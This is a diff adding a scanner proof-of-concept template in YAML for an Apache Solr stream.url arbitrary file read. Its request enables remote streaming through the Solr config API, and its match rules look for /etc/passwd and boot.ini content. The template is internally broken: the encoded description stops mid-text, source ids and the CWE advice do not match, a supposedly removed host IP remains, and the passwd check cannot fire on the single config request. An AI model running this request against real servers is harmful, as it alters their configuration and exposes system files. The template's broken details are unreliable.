@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-6138'
+Name: 'Apache Solr stream.url 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/solr/ckan/config'
+    Headers: |-
+      Content-Type: application/json
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.82 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Referer: http://118.31.46.134:8983/solr/ckan/config
+    PostData: |-
+      {"set-property":{"requestDispatcher.requestParsers.enableRemoteStreaming":true},"olrkzv64tv":"="}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr stream.url 任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Solr stream.url 任意文件读取漏洞%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EApache Solr 存在任意文件读取漏洞，攻击者可以在未授权的情况下获取目标服务器敏感文件。%3C/p%3E
+  %3Cp%3E参考链接：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3EApache Solr 组件安全概览 %3Ca href="https://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ"%3Ehttps://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://mp.weixin.qq.com/s/HMtAz6_unM1PrjfAzfwCUQ"%3Ehttps://mp.weixin.qq.com/s/HMtAz6_unM1PrjfAzfwCUQ%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EApache Solr <= 8.8.1
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="Solr Admin"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E访问 Solr Admin 管理员页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892507220.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E获取core的信息%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://xxx.xxx.xxx.xxx/solr/admin/cores?indexInfo=false&wt=json
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892241470.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E发送请求%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892481352.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E请求包如下%3C/p%3E
+  %
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-11730）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111730
+  https://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ
+  https://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ%3C/a%3E%3C/li%3E
+  https://mp.weixin.qq.com/s/HMtAz6_unM1PrjfAzfwCUQ
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr stream.url 任意文件读取漏洞
+    Description: |
+      【语料描述】Apache Solr stream.url 任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Solr stream.url 任意文件读取漏洞%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EApache Solr 存在任意文件读取漏洞，攻击者可以在未授权的情况下获取目标服务器敏感文件。%3C/p%3E
+      %3Cp%3E参考链接：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3EApache Solr 组件安全概览 %3Ca href="https://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ"%3Ehttps://mp.weixin.qq.com/s/3WuWUGO61gM0dBpwqTfenQ%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://mp.weixin.qq.com/s/HMtAz6_unM1PrjfAzfwCUQ"%3Ehttps://mp.weixin.qq.com/s/HMtAz6_unM1PrjfAzfwCUQ%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EApache Solr <= 8.8.1
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="Solr Admin"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E访问 Solr Admin 管理员页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892507220.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E获取core的信息%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://xxx.xxx.xxx.xxx/solr/admin/cores?indexInfo=false&wt=json
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892241470.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E发送请求%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664892481352.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E请求包如下%3C/p%3E
+      %
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-11730）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-11730)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-11730). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
